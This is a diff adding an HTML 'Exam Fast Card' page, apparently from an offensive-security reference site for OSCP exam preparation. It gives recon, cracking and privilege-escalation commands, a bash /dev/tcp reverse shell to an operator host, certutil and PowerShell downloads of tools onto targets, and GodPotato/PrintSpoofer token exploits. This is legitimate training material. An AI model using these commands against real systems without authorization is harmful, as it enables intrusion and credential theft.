@@ -1,0 +1,307 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Exam Fast Card</title>
+<meta name="description" content="One low-density exam-day surface: policy red-lines, the core loop, the commands you retype on every box, and links into the full reference">
+<link rel="stylesheet" href="style.css">
+<link rel="stylesheet" href="layout.css">
+  <link rel="icon" href="data:image/svg+xml,%3Csvg%20xmlns=%27http://www.w3.org/2000/svg%27%20viewBox=%270%200%2064%2064%27%3E%3Crect%20width=%2764%27%20height=%2764%27%20rx=%2712%27%20fill=%27%23121318%27/%3E%3Cpath%20d=%27M15%2020l14%2012-14%2012M34%2045h15%27%20fill=%27none%27%20stroke=%27%23a49ab8%27%20stroke-width=%276%27%20stroke-linecap=%27round%27%20stroke-linejoin=%27round%27/%3E%3C/svg%3E">
+<link rel="stylesheet" href="study.css">
+</head>
+<body>
+<a class="skip-link" href="#main-content">Skip to content</a>
+<header class="site-header"><div class="masthead"><a class="brand" href="index.html"><b>offsec</b> / reference</a><nav class="site-groups" aria-label="Main categories"><a class="exam-tab" aria-current="true" href="exam.html">Exam</a><a href="quick-cards.html">Cards</a><a href="enumeration.html#first-pass">Recon</a><a href="web-card.html#first">Web</a><a href="lpe-card.html">Host</a><a href="ad-creds-card.html#start">AD</a><a href="foundations.html">Study</a><a href="cloud-containers.html">Platforms</a></nav><button class="search-launch" type="button" data-open-search>Search <kbd>Ctrl K</kbd></button><details class="site-directory"><summary>All pages</summary><nav class="directory-grid" aria-label="All pages and shortcuts"><div class="directory-home"><b>Home</b><a href="index.html">Offensive security reference</a></div><div><b>Exam</b><a href="exam.html" aria-current="page">Exam card</a><a href="cheatsheet.html">Checklist</a><a href="stuck-notes.html">Stuck notes</a><a href="tracker.html">Tracker</a><a href="reporting.html">Reporting</a><a href="report-builder.html">Report builder</a><a href="reports.html">Example reports</a><a href="exam-tool-rules.html">Tool rules</a><a href="assessment.html">Assessment &amp; retest</a><a href="workflows.html">Next step &amp; fallback</a><a href="field-reporting.html">Evidence &amp; submission</a><a href="field-fallbacks.html">Exam-day fallbacks</a><a href="field-reporting-checklist.html">Reporting checklist</a></div><div><b>Quick cards</b><a href="quick-cards.html">Choose a task</a><a href="web-card.html">Web foothold</a><a href="shell-card.html">Shell and terminal</a><a href="transfer-card.html">File transfer</a><a href="lpe-card.html">Privilege escalation</a><a href="ad-creds-card.html">AD credentials</a><a href="host-creds-card.html">Standalone credentials</a><a href="access-card.html">Credential access</a><a href="creds-card.html">Credential sources</a><a href="scripts-card.html">Run or adapt a script</a><a href="powershell-card.html">PowerShell scripts</a><a href="database-card.html">Database session</a><a href="pivot-card.html">Pivot and route</a></div><div><b>Enumerate</b><a href="enumeration.html">Enumeration</a><a href="services.html">Services</a><a href="output.html">Tool output</a><a href="recognize.html">Recognize → Verify</a><a href="field-autorecon.html">AutoRecon guide</a></div><div><b>Web</b><a href="web.html">Web decisions</a><a href="web-manual.html">Manual workbench</a><a href="browser-security.html">Browser &amp; federation</a></div><div><b>Exploit</b><a href="tools.html">Command hub</a><a href="chains.html">Chaining</a><a href="transfers.html">File movement</a><a href="privesc.html">Privilege escalation</a><a href="penelope.html">Penelope guide</a><a href="evil-winrm.html">Evil-WinRM</a><a href="tool-sources.html">Tool sources &amp; build</a><a href="credentials.html">Credentials</a><a href="pivoting.html">Pivoting</a><a href="credential-workflows.html">Credential tasks</a><a href="script-workflows.html">Script tasks</a><a href="dll-hijack-workflow.html">DLL hijacking</a></div><div><b>AD</b><a href="ad.html">Active Directory</a><a href="nxc-modules.html">NetExec modules</a><a href="kerberos-workflows.html">Kerberos tickets</a><a href="identity-workflows.html">Identity workflows</a><a href="field-bloodhound.html">BloodHound guide</a></div><div><b>Study</b><a href="foundations.html">Foundations</a><a href="study.html">PEN-200 study</a><a href="advanced.html">Specialist labs</a><a href="htb.html">HTB workflow</a><a href="references.html">References</a><a href="oscp-crosswalk.html">OSCP coverage check</a><a href="recognition-static.html">Static recognition catalog</a><a href="checklist-static.html">Static checklist</a></div><div><b>Platforms</b><a href="cloud-containers.html">Cloud &amp; containers</a><a href="source-ci.html">Source &amp; CI/CD</a><a href="platforms.html">Hosts, networks &amp; devices</a><a href="binary-forensics.html">Binary, forensics &amp; crypto</a></div><div class="directory-shortcuts"><b>Direct section shortcuts</b><a href="oscp-function-compatibility.html?study=pen200">OSCP tool function audit</a><a href="reporting.html#nav-qa">Report final QA</a><a href="study.html#nav-scanning">Vulnerability-scanning theory</a><a href="privesc.html#linux-privilege-escalation-manual-fallback">Manual Linux privilege escalation</a><a href="privesc.html#windows-privilege-escalation-manual-fallback">Manual Windows privilege escalation</a><a href="tools.html#shells-and-transfer-writable-directories">Writable-directory checks</a><a href="privesc.html#windows-privilege-escalation-mimikatz">Mimikatz</a><a href="tools.html#operator-qol">Terminal and file helpers</a><a href="enumeration.html#niche">Niche enumeration</a><a href="web-manual.html#stuck">Manual web: stuck protocol</a><a href="nxc-modules.html#nav-lsassy-under-pressure">lsassy troubleshooting</a><a href="output.html#reading-contract">How to interpret tool output</a><a href="identity-workflows.html#adcs-taxonomy">Certificate taxonomy</a><a href="oscp-crosswalk.html#bok-map">Current public OSCP crosswalk</a><a href="credential-workflows.html#ad-credential-flow">AD credential route</a><a href="credential-workflows.html#standalone-credential-flow">Standalone credential route</a><a href="script-workflows.html#run-enumerator">Run one enumerator</a><a href="transfer-card.html#verify">Verify a transferred file</a><a href="database-card.html#context">Database identity and capability</a></div><div class="directory-added"><b>Build &amp; research</b><a href="poc-build-hub.html">PoC build &amp; repair</a><a href="kali-cpp-poc-card.html">Kali C/C++ PoC build</a><a href="exploit-research.html">Exploit research</a></div><div class="directory-improvements"><b>Exam &amp; recovery</b><a href="diagnostic-hub.html">Error-first diagnostics</a><a href="oscp-command-quickcheck.html">OSCP command labels</a><a href="tool-readiness.html">Local tool preflight</a><a href="offline-use.html">Offline reference</a></div><div class="directory-privileges"><b>Windows token rights</b><a href="whoami-priv-card.html">whoami /priv quick triage</a><a href="windows-privilege-baselines.html">All 36 privileges</a><a href="runascs-reference.html">RunasCs execution</a><a href="windows-token-effective-access.html">Token and effective access</a><a href="gpo-control-workflow.html">GPO control workflow</a><a href="runascs-failure-matrix.html">RunasCs failure analysis</a><a href="oscp-workflow-eligibility.html">OSCP workflow eligibility</a><a href="windows-privilege-playbooks.html">Eight privilege playbooks</a></div><div class="directory-privilege-playbooks"><b>Privilege playbooks</b><a href="windows-privilege-playbooks.html">Eight privilege routes</a><a href="windows-token-context.html">Token and access context</a><a href="gpo-control-impact.html">GPO impact</a><a href="windows-privilege-failures.html">Failure diagnosis</a></div><div class="directory-local-labs"><b>Local services and labs</b><a href="local-service-access.html">Native clients and local services</a></div></nav></details></div><nav class="page-tabs" aria-label="Exam pages"><a href="exam.html" aria-current="page">Exam card</a><a href="cheatsheet.html">Checklist</a><a href="tracker.html">Tracker</a><a href="report-builder.html">Report builder</a></nav></header><div class="reference-utilities" data-layout-ui=""><details class="oscp-safety-banner" id="oscp-tool-policy-warning"><summary>OSCP tool rules</summary><div class="utility-body"><strong>Check the function and prerequisites.</strong> Tool names do not grant permission. Verify exact flags, modules, spoofing/automation restrictions, and Metasploit one-target limits. <a href="oscp-tool-safety.html?study=pen200">Review tool eligibility and command prerequisites</a>.</div></details><details class="study-settings"><summary>Study settings</summary><div class="study-bar" data-layout-ui=""><label for="study-mode-select">Study mode</label><select id="study-mode-select" disabled><option value="all">All content</option><option value="pen200">OSCP / PEN-200</option><option value="gxpn">GXPN</option><option value="gxcs">GXCS</option><option value="gxpt">GXPT</option><option value="osep">OSEP</option><option value="cissp">CISSP</option><option value="cpts">CPTS</option></select><button type="button" class="btn" id="study-mode-apply" disabled>Apply</button><a href="study-hub.html">Study routes</a><a href="index.html?study=all#encyclopedia-map">All content</a><p class="study-mode-status" id="study-mode-status" role="status" aria-live="polite">Study controls need JavaScript. The static Study routes and All content links work without it.</p><div class="study-save-actions" id="study-save-actions" hidden><button class="btn" type="button" id="study-switch-export">Export study recovery</button><button class="btn" type="button" id="study-switch-continue">Continue after export</button><button class="btn" type="button" id="study-switch-cancel">Stay on this page</button></div></div>
+</details></div><noscript><div class="wrap script-fallback"><strong>JavaScript is disabled.</strong> Read with All pages, topic links and browser Find. <a href="recognition-static.html">Static recognition catalog</a> · <a href="checklist-static.html">Static checklist</a> · <a href="workflows.html#manual-journal">Manual tracker</a>. Saved OSCP filters and progress do not apply.</div><style>.back-top{position:static;display:block;width:max-content;margin:1rem}.site-header{position:relative}.masthead{display:flex;flex-wrap:wrap;align-items:center}.masthead .brand{flex:0 1 auto;min-width:0}.site-directory{flex:0 1 auto;min-width:0;max-width:100%}.site-directory[open]{flex:0 0 100%}.site-directory[open]>summary{width:max-content;max-width:100%}.site-directory .directory-grid{position:static;width:100%;max-height:none;overflow:visible}.search-launch,.jump-toolbar,.topic-filter-label,#topic-filter,.rx-search,.rx-chips,.rx-evidence,.copy,.mode-switch,.controls,.picker-controls,.filterbar,.transfer-picker,.transfer-search,.bar{display:none!important}.site-directory{display:block!important}</style></noscript>
+
+<aside class="wrap note"><strong>Scoring depends on start time:</strong> before 1 December 2026 08:00 GMT, use the 70-point raw model; later attempts use equated scaled scoring. See <a href="exam.html#current-exam-scoring">exam facts</a>. Exam rules apply at the function level: <a href="oscp-command-quickcheck.html">command checks</a> · <a href="diagnostic-hub.html">error triage</a>. AI/chatbot help is forbidden during the exam.</aside><main class="wrap" id="main-content" tabindex="-1"><h1>Exam fast card</h1><p class="lede">The page to open first, and to come back to when the tabs pile up. Nothing new lives here—every block is the shortest form of something on a deeper page, with a link to that page. When you are tired, work top to bottom: red-lines, loop, the command you need, then go deep only if the fast form fails.</p><aside class="wrap note"><strong><a href="field-duress-card.html">DURESS CARD</a></strong> — stuck, tired or panicking: one page of exact commands and rules. Two habits decide the exam: <em>verify the strongest lead already in your output</em> (actor, effective right, privileged consumer and trigger) and <em>test new credentials against justified host and account-store pairs</em>, recording the outcome.</aside>
+<div class="hero-meta"><span class="tag core">START HERE</span><span class="tag care">RED-LINES FIRST</span><span class="tag manual">LINKS INTO DEPTH</span></div>
+<p class="note"><a href="workflows.html">Next step and fallback</a> · native interactive access, empty output, connection failure and manual tracker.</p>
+<p class="note"><strong>This card is the “what do I retype + what are the red-lines” page.</strong> For “have I done everything?” use the <a href="cheatsheet.html">Checklist</a>; for “what do I do from my current state?” use <a href="enumeration.html">Enumeration</a>.</p>
+
+<nav class="mini-nav" aria-label="Fast card sections">
+  <a href="#redlines">Red-lines</a><a href="#pipeline">Pipeline</a><a href="#loop">Core loop</a><a href="#recon">Recon</a><a href="#access">Get a shell</a>
+  <a href="#move">Move &amp; transfer</a><a href="#crack">Crack</a><a href="#privesc">Privesc first move</a><a href="#proof">Capture proof</a><a href="#report-notes">Report notes</a><a href="#loot">Targeted handoff</a><a href="#ad">AD</a>
+  <a href="#facts">Exam facts</a><a href="#deeper">Go deeper</a>
+</nav>
+
+<div class="jump-toolbar" data-layout-ui=""><label for="section-jump">On this page</label><select id="section-jump"><option value="">Jump to a section…</option><option value="redlines">Red-lines — do not score zero</option><option value="pipeline">The engagement pipeline</option><option value="loop">The loop you repeat on every host</option><option value="recon">Recon</option><option value="access">Get and stabilize a shell</option><option value="move">Move credentials and files</option><option value="crack">Crack</option><option value="privesc">Privilege escalation — first move</option><option value="proof">Capture and submit proof immediately</option><option value="report-notes">Make the path report-ready while it is fresh</option><option value="loot">Targeted handoff before you leave</option><option value="ad">Active Directory</option><option value="facts">Exam facts</option><option value="deeper">Go deeper</option></select><button class="topics-toggle" type="button" aria-controls="topic-directory" aria-expanded="false">Topics</button></div><details class="topic-directory" data-layout-ui="" id="topic-directory"><summary>Browse every topic on this page <span>14</span></summary><label class="topic-filter-label" for="topic-filter">Filter topic titles</label><input id="topic-filter" type="search" placeholder="Find a subsection…"><nav aria-label="All topics on this page"><ul class="topic-list"><li class="topic-major"><a href="#redlines">Red-lines — do not score zero</a></li><li class="topic-major"><a href="#pipeline">The engagement pipeline</a></li><li class="topic-major"><a href="#loop">The loop you repeat on every host</a></li><li class="topic-major"><a href="#recon">Recon</a></li><li class="topic-major"><a href="#access">Get and stabilize a shell</a></li><li class="topic-major"><a href="#move">Move credentials and files</a></li><li class="topic-major"><a href="#crack">Crack</a></li><li class="topic-major"><a href="#privesc">Privilege escalation — first move</a></li><li class="topic-major"><a href="#proof">Capture and submit proof immediately</a></li><li class="topic-major"><a href="#report-notes">Make the path report-ready while it is fresh</a></li><li class="topic-major"><a href="#loot">Targeted handoff before you leave</a></li><li class="topic-major"><a href="#ad">Active Directory</a></li><li class="topic-major"><a href="#facts">Exam facts</a></li><li class="topic-major"><a href="#deeper">Go deeper</a></li></ul></nav><p class="topic-empty" hidden>No matching titles. Use Search site to search inside the notes.</p></details><h2 id="redlines">Red-lines — do not score zero</h2>
+<div class="attention-grid">
+  <div class="attention-card stop"><strong>Never</strong><p>SQLmap/SQLninja, db_autopwn/browser_autopwn, mass scanners (Nessus/OpenVAS), commercial tools or services (Burp Pro, Metasploit Pro), spoofing/poisoning, decoys, AI chatbots/LLMs, or any restricted feature inside a permitted tool. Using one can zero the affected target. Before the exam, remove AI assistants from your exam VM.</p></div>
+  <div class="attention-card"><strong>Metasploit = one target</strong><p>Auxiliary/Exploit/Post and Meterpreter on a single machine for the whole exam, and it cannot pivot. <code>msfvenom</code> and <code>multi/handler</code> are fine everywhere with non-Meterpreter payloads.</p></div>
+  <div class="attention-card"><strong>Proof</strong><p>A web shell or returned command output is not the proof path. Get an interactive shell, then read each proof from its original location under the required identity.</p></div>
+  <div class="attention-card go"><strong>Named-usable</strong><p>Nmap/NSE, Nikto, DirBuster, Burp Free; the FAQ-named AD tools. The name is allowed; a restricted feature inside it is not.</p></div>
+</div>
+<p class="note">Full wording and the tool-by-tool table: <a href="exam-tool-rules.html#oscp">Exam rules &amp; tool legality</a>. Recheck the current <a href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide">Exam Guide</a> on exam week.</p>
+
+<h2 id="pipeline">The engagement pipeline</h2>
+<p class="note">The whole process, end to end. Each host runs the attack loop below; these six stages carry you from first contact to a submitted report. Every stage links to its section or full page.</p>
+<div class="core-path" aria-label="Engagement pipeline">
+  <a href="#recon"><b>1 · Enumerate</b><span>All TCP, targeted UDP, services, names, versions. Full: <em>enumeration flow</em>.</span></a>
+  <a href="#access"><b>2 · Exploit</b><span>Land a foothold, then escalate — web, service, or AD.</span></a>
+  <a href="#report-notes"><b>3 · Note</b><span>Record every step live: command, screenshot, result.</span></a>
+  <a href="#loot"><b>4 · Follow the lead</b><span>Recover only the credential, configuration or route needed for the next objective.</span></a>
+  <a href="tools.html#remediation"><b>5 · Refresh / Undo</b><span>Re-enumerate as the new identity; undo and log every state change.</span></a>
+  <a href="reporting.html"><b>6 · Report</b><span>Interactive-shell proof, then the <code>.7z</code> submission.</span></a>
+</div>
+
+<h2 id="loop">The loop you repeat on every host</h2>
+<div class="cue-strip" aria-label="Core operating loop">
+  <div class="cue" data-step="1"><b>Discover</b><span>All TCP, separate UDP, names and versions.</span></div>
+  <div class="cue" data-step="2"><b>Map</b><span>Service-native or NetExec from the ports you saw.</span></div>
+  <div class="cue" data-step="3"><b>Test</b><span>Change one variable; keep a clean baseline.</span></div>
+  <div class="cue" data-step="4"><b>Move</b><span>Smallest command that proves the next capability.</span></div>
+  <div class="cue" data-step="5"><b>Re-enum</b><span>Restart after every new identity, secret, host, privilege or route.</span></div>
+  <div class="cue" data-step="6"><b>Record</b><span>Command, screenshot, result — at every step, not saved for the end.</span></div>
+</div>
+<div class="recheck-strip"><strong>Reset trigger:</strong> a new credential, hostname, group, shell, local-admin result, ticket, certificate, or subnet changes the attack surface. Add it to the <a href="field-decision-workbook.html#cross-host-synthesis">cross-host ledger</a>, then rerun the relevant check before chasing a new exploit. Stuck? <a href="enumeration.html#stuck">Ten-minute second pass</a>.</div>
+<aside class="callout" aria-label="Evidence to decision status"><strong>Keep four records current:</strong> <a href="field-decision-workbook.html#run-health">scan health</a> · <a href="field-decision-workbook.html#lead-verification">strongest lead</a> · <a href="field-decision-workbook.html#credential-and-access-matrix">credential access</a> · <a href="field-decision-workbook.html#evidence-to-report">proof and report evidence</a>. Each row links to the exact saved run; an untested idea stays a hypothesis.</aside>
+
+<h2 id="recon">Recon</h2>
+<p class="command-context">Kali · Bash</p>
+<pre><button class="copy" type="button">copy</button><code>mkdir -p scans
+nmap -p- -Pn -oA scans/full-tcp $IP
+PORTS=$(awk -F/ '/^[0-9]+\/tcp[[:space:]]+open/ {print $1}' scans/full-tcp.nmap | paste -sd,)
+if [ -n "$PORTS" ]; then
+  nmap -sCV -Pn -p "$PORTS" -oA scans/services "$IP"
+else
+  printf 'No open TCP ports; verify reachability and review UDP.\n'
+fi
+sudo nmap -sU -Pn --top-ports 50 -oA scans/top-udp $IP</code></pre>
+<pre><button class="copy" type="button">copy</button><code># First contact on supported protocols (NFS: use rpcinfo/showmount first)
+nxc smb "$IP"
+nxc smb "$IP" -u '' -p '' --shares --pass-pol
+ffuf -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -u http://$IP/FUZZ -ac -fc 404</code></pre>
+<p class="note"><strong>Validate one known pair first:</strong> use supplied or recovered credentials against the intended service. Before guesses or defaults, establish a cumulative per-account attempt budget across services, hosts and domain controllers; a fresh tool does not reset lockout counters. If policy is unknown, avoid a spray and use one justified known pair. Full: <a href="credentials.html#credential-attacks">credential lockout gate</a>.</p>
+<p class="command-context" id="autorecon-exam-recon">Kali · Bash · optional sweep alongside the manual scans</p>
+<pre><button class="copy" type="button">copy</button><code>autorecon-exam --udp "$IP"                                # standalone: all TCP + top 100 UDP
+autorecon-exam --udp "$IP" --global.domain "$DOMAIN"      # AD set: run this instead when domain is known
+# Read the printed run path, then &lt;run&gt;/$IP/_triage.md and _coverage.md.
+# Report: import &lt;run&gt;/$IP/_sysreptor.json into SysReptor.</code></pre>
+<p class="note">Run only one of the two examples. The wrapper uses the reviewed user config and plugins; its separate sudo UDP scan feeds the SNMP follow-up when 161/udp is observed. The first pass uses 40 directory threads and shorter web/DNS lists; expand after reading the baseline and response shape. Direct <code>sudo autorecon</code> reads a separate root copy—re-run Super-AutoRecon&#8217;s <code>./install.sh</code> to refresh it first. <a href="field-autorecon.html#local-additions">What it runs</a> · <a href="field-reporting.html#custom-tools-and-citations">How to cite it</a>.</p>
+<p class="note">→ full: <a href="enumeration.html#external">Enumeration flow</a> · <a href="services.html">Services by port</a> · <a href="tools.html#recon">Recon commands</a></p>
+
+<h2 id="access">Get and stabilize a shell</h2>
+<p class="command-context">Kali · Bash · listener first</p>
+<pre><button class="copy" type="button">copy</button><code># Choose ONE listener on this port; two handlers cannot bind the same address/port.
+penelope -O -i tun0 -p "$LPORT" # default: auto PTY, F12 menu, privesc modules
+# Fallback, in a separate run:
+rlwrap nc -lvnp $LPORT          # raw shells; rlwrap on the LISTENER side</code></pre>
+<p class="command-context">Target · Linux shell</p>
+<pre><button class="copy" type="button">copy</button><code>bash -c 'bash -i &gt;&amp; /dev/tcp/LHOST/LPORT 0&gt;&amp;1'
+# Once connected, if Python is present:
+python3 -c 'import pty;pty.spawn("/bin/bash")'</code></pre>
+<p class="note">Penelope upgrades the shell for you. The Python PTY, <code>stty</code> and <code>TERM</code> steps below are only for the <code>nc</code> fallback.</p>
+<p class="command-context">Kali · Bash · nc fallback · suspend the raw listener with Ctrl-Z first</p>
+<pre><button class="copy" type="button">copy</button><code>stty raw -echo; fg</code></pre>
+<p class="command-context">Target · Linux shell · after foregrounding</p>
+<pre><button class="copy" type="button">copy</button><code>export TERM=xterm</code></pre>
+<p class="note">If the listener exits with your terminal left raw or echo disabled, run <code>stty sane</code> in the local Kali terminal (type it even if characters are invisible). An existing SSH, WinRM/PSSession or RDP interactive session may already meet your next need; do not add a reverse shell by habit. See <a href="workflows.html#interactive">native interactive access</a>.</p>
+<p class="note">→ full: <a href="tools.html#shells-and-transfer-reverse-shells">Reverse shells</a> (PowerShell, base64, bind) · <a href="tools.html#shells-and-transfer-stabilize">Stabilize</a> · <a href="tools.html#shells-and-transfer-payload-generation">msfvenom</a></p>
+
+<h2 id="move">Move credentials and files</h2>
+<p class="command-context">Kali · Bash</p>
+<p class="note" id="exam-credential-transition">Use the <a href="ad-creds-card.html#start">AD known-pair route</a> or <a href="host-creds-card.html#context">standalone identity route</a>, then compare the <a href="credential-workflows.html#access-matrix">specific service capability</a>. A new host/service does not reset the account’s attempt history.</p><details class="recipe-variants" id="exam-range-reference" data-content-status="historical" data-current-route="exam.html#exam-credential-transition" data-correction="These range examples can generate many attempts. Start with one evidenced identity, host and service, including the NetExec file-collision guard."><summary>Earlier reference — read the correction first</summary><div class="variant-body"><p class="note"><strong>Historical reference.</strong> These range examples can generate many attempts. Start with one evidenced identity, host and service, including the NetExec file-collision guard. <a href="exam.html#exam-credential-transition">Use the current procedure</a>.</p><pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># Validate one pair, then look at what it grants (auth != admin)
+nxc smb "$RANGE" -u "$U" -p "$P" --shares
+nxc winrm "$RANGE" -u "$U" -p "$P"
+nxc smb "$TGT" -u "$U" -H "$NTHASH"        # pass-the-hash check</code></pre></div></details>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># Serve only an isolated folder after reviewing its files and symlinks:
+mkdir -p "$PWD/serve"
+python3 -m http.server 8000 --bind "$LHOST" --directory "$PWD/serve"
+# Put only the intended FILE in serve; stop the server after use.
+# Copy-file alternatives below run in a separate operator terminal.
+REMOTE="\\Windows\\Temp\\$(basename "$FILE")"
+nxc smb "$IP" -u "$U" -p "$P" --put-file "$FILE" "$REMOTE"
+nxc smb "$IP" -u "$U" -p "$P" --get-file "$REMOTE" "./$(basename "$FILE")-$IP"</code></pre>
+<p class="command-context">Target · Windows PowerShell download</p>
+<pre><button class="copy" type="button">copy</button><code>$LHOST = 'KALI-VPN-IP'; $FILE = 'tool.exe'
+iwr -UseBasicParsing "http://${LHOST}:8000/$FILE" -OutFile "$env:TEMP\$FILE"</code></pre>
+<p class="command-context">Target · Windows CMD download alternative</p>
+<pre><button class="copy" type="button">copy</button><code>set "LHOST=KALI-VPN-IP"
+set "FILE=tool.exe"
+certutil -urlcache -split -f "http://%LHOST%:8000/%FILE%" "%TEMP%\%FILE%"</code></pre>
+<p class="note">→ full: <a href="transfers.html">File movement</a> (situation picker, verify, failure router) · <a href="enumeration.html#credential">Credential differential</a></p>
+
+<h2 id="crack">Crack</h2>
+<p class="command-context">Kali · Bash</p>
+<p class="note" role="note"><strong>Illustrative template — not runnable as shown.</strong> Replace the redacted or angle-bracket values with verified values before adapting these commands. Copy is disabled for this example.</p><pre data-copy-kind="sketch" data-template-risk="unfilled"><code>hashcat h.txt /usr/share/wordlists/rockyou.txt          # no -m: autodetect (6.2.2+); lists candidates if ambiguous
+nth --text '&lt;hash&gt;'                                 # or identify first
+hashcat -m 1000 h.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule
+# modes: NTLM 1000 · sha512crypt 1800 · bcrypt 3200
+#        Kerberoast 13100 · AS-REP 18200 · NetNTLMv2 5600</code></pre>
+<p class="note">→ full: <a href="credentials.html#credential-attacks">Credential attacks</a> (file-format converters, targeted wordlists, lockout gate)</p>
+
+<h2 id="privesc">Privilege escalation — first move</h2>
+<p class="note">After a local enumerator, <a href="output.html#local-enumerator-status">classify each result as observed, a bounded negative, unmeasured or partial</a>. A highlighted lead and an empty summary both need their collection context.</p>
+<p class="command-context">Target · Linux</p>
+<pre><button class="copy" type="button">copy</button><code>id; sudo -l; cat /etc/doas.conf 2&gt;/dev/null
+find / -xdev -perm -4000 -type f 2&gt;/dev/null   # SUID
+getcap -r / 2&gt;/dev/null
+crontab -l; cat /etc/crontab; systemctl list-timers --all</code></pre>
+<p class="command-context" data-from="duress">Target · Windows · gate first, then the four service questions (duress card §3)</p>
+<pre data-copy-shell="cmd" data-from="duress"><button class="copy" type="button">copy</button><code>whoami /priv &amp; whoami /groups
+REM Check the returned SERVICE_START_NAME, START_TYPE and BINARY_PATH_NAME.
+sc qc SVC
+REM (F) (M) (W) for Users / Authenticated Users / Everyone / you = writable exe
+icacls "C:\path\to\svc.exe"
+REM same on the FOLDER = replace the exe or drop a DLL it loads
+icacls "C:\path\to"
+REM RP = start, WP = stop, DC = change config, for AU / BU / IU / WD or your SID
+sc sdshow SVC</code></pre>
+<p class="note" data-from="duress">A writable exe or folder associated with a startable LocalSystem service is a strong lead. Verify the effective right, exact path loaded by the privileged process, and trigger; then record the result of one controlled attempt. A shortcut or scanner label does not establish elevated execution. <a href="field-decision-workbook.html#lead-verification">Lead-verification row</a>.</p>
+<p class="note" data-from="duress">Without SeImpersonate, a DLL hijack into a process that runs as <em>you</em> gains nothing. Only hijack processes that run as SYSTEM.</p>
+<p class="command-context">Target · Windows</p>
+<pre><button class="copy" type="button">copy</button><code>whoami /all
+whoami /priv        # privilege presence is a lead; inspect enabled state and context</code></pre>
+<details><summary>Conditional token exploitation alternatives</summary><p>Use only after verifying token privileges, the exact exploit prerequisites, target build, process architecture and a writable/executable staging path. Choose one matching implementation; a listed privilege alone does not prove success. See <a href="privesc.html#windows-privilege-escalation-token-privileges">the full prerequisite path</a>.</p><p class="command-context">Target · Windows shell · choose one verified alternative</p><pre><button class="copy" type="button">copy</button><code>.\GodPotato-NET4.exe -cmd "cmd /c whoami"
+# Alternative only when PrintSpoofer prerequisites hold:
+.\PrintSpoofer64.exe -i -c powershell.exe</code></pre></details>
+<p class="command-context">Penelope menu (F12) · second opinion while you keep checking by hand</p>
+<pre><code>run lse                                          # Linux · in memory, output saved on Kali
+run peass_ng                                     # Linux · LinPEAS in memory
+run upload_privesc_scripts pspy                  # Linux · then ./pspy64 -p
+run upload_privesc_scripts winpeas privesccheck  # Windows · into the shell's cwd
+run upload_potato GodPotato                      # Windows · only after whoami /priv
+run cleanup                                      # before you leave the host</code></pre>
+<p class="note">Stand in a writable directory in the shell before <code>run</code>; uploads land there. → <a href="penelope.html">Penelope modules</a> (build check, exact tool names, what <code>-O</code> does and doesn't block).</p>
+<p class="note">Automation is a second opinion, not the prerequisite. → full: <a href="privesc.html#linux-privilege-escalation-manual-fallback">Linux manual pass</a> · <a href="privesc.html#windows-privilege-escalation-manual-fallback">Windows manual pass</a> · <a href="privesc.html#windows-privilege-escalation-token-privileges">Token privileges</a> · <a href="enumeration.html#dependencies">Privileged-consumer chain</a></p>
+
+<h2 id="proof">Capture and submit proof immediately</h2>
+<p class="note"><strong>Do this when each objective is reached—not at the end.</strong> From a fully interactive shell, read <code>local.txt</code> or <code>proof.txt</code> from its original location. Put the proof value and the target IP from <code>ipconfig</code>, <code>ifconfig</code>, or <code>ip addr</code> in the same screenshot, then submit the value in the control panel before the exam ends. Submission status does not validate the proof value; compare it with the original file and preserve the screenshot.</p>
+<p class="command-context">Target · Windows CMD or PowerShell · use the verified literal path</p>
+<pre><button class="copy" type="button">copy</button><code>whoami
+ipconfig
+type "C:\Users\ACTUAL-USER\Desktop\local.txt"</code></pre>
+<p class="command-context">Target · Windows CMD or PowerShell · after escalation</p>
+<pre><button class="copy" type="button">copy</button><code>whoami
+ipconfig
+type "C:\Users\Administrator\Desktop\proof.txt"</code></pre>
+<p class="command-context">Target · Linux · use the verified literal path</p>
+<pre><button class="copy" type="button">copy</button><code>id
+ip addr
+cat /home/ACTUAL-USER/local.txt
+# After escalation:
+cat /root/proof.txt</code></pre>
+<div class="recheck-strip"><strong>Four-state check:</strong> found in an interactive shell → screenshot includes proof and IP → value submitted in the control panel → path and steps preserved in your report notes. A returned command result or web shell alone does not satisfy the proof requirement.</div>
+
+<h2 id="report-notes">Make the path report-ready while it is fresh</h2>
+<p class="note"><strong>Exam night:</strong> <a href="field-reporting-checklist.html">one-page reporting checklist</a> (per-host import, citations, pre-export checks, submission).</p>
+<pre><button class="copy" type="button">copy</button><code>Target / IP:
+Objective and final identity:
+Discovery evidence and affected service/version:
+Foothold — exact commands, request, payload source, and success evidence:
+Privilege escalation — prerequisite, exact commands, trigger, and success evidence:
+Proof path, screenshot filename, and control-panel submission state:
+Files transferred or changed, original values, and cleanup:
+Failures worth preserving and the observation that changed the route:</code></pre>
+<p class="note" id="offline-report-use-1">The <a href="report-builder.html">offline report builder</a> formats your own notes and checks required fields. Review its actual behavior and current rules; local processing alone is not provider approval. Use no chatbot assistance during the exam or report-writing phase.</p><details class="recipe-variants" id="offline-report-use-1-reference" data-content-status="historical" data-current-route="exam.html#offline-report-use-1" data-correction="The older claim of exam legality was too broad. Offline behavior does not by itself establish permission."><summary>Earlier reference — read the correction first</summary><div class="variant-body"><p class="note"><strong>Historical reference.</strong> The older claim of exam legality was too broad. Offline behavior does not by itself establish permission. <a href="exam.html#offline-report-use-1">Use the current procedure</a>.</p><p class="note">Fill this live in the <a href="report-builder.html">report builder</a> — an offline, no-AI page that turns these notes into OffSec-structured Markdown and checks it against the proof rules before you package. It is exam-legal: nothing leaves your browser.</p></div></details>
+<div class="grid-2">
+<div class="panel"><h3>Modified public exploit</h3><p>Keep the source URL, your modified code, the shellcode-generation command when applicable, highlighted changes, and why each change was required. Preserve the original beside the edited copy.</p></div>
+<div class="panel"><h3>Reproduction check</h3><p>Write from a clean starting state: prerequisites, ordered commands, expected evidence, identity boundaries, and cleanup. A screenshot supports a step; it does not replace the step.</p></div>
+</div>
